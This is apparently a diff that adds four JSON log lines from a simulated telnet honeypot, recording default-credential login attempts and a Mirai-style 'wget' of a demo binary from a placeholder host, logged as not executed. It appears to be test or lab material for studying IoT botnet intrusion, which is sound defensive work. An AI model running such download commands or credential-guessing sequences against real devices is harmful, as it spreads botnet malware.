@@ -1,0 +1,4 @@
+{"timestamp": "2026-12-23T14:53:53.923233+00:00", "source_ip": "172.23.0.3", "service": "telnet-simulator", "event": "auth_failed", "username": "root"}
+{"timestamp": "2026-12-23T14:53:54.928252+00:00", "source_ip": "172.23.0.3", "service": "telnet-simulator", "event": "auth_failed", "username": "user"}
+{"timestamp": "2026-12-23T14:53:55.933351+00:00", "source_ip": "172.23.0.3", "service": "telnet-simulator", "event": "auth_success", "username": "admin"}
+{"timestamp": "2026-12-23T14:53:55.937054+00:00", "source_ip": "172.23.0.3", "service": "telnet-simulator", "event": "simulated_download_command", "username": "admin", "command": "wget http://firmware.invalid/mirai-demo.bin", "executed": false, "network_request_made": false}
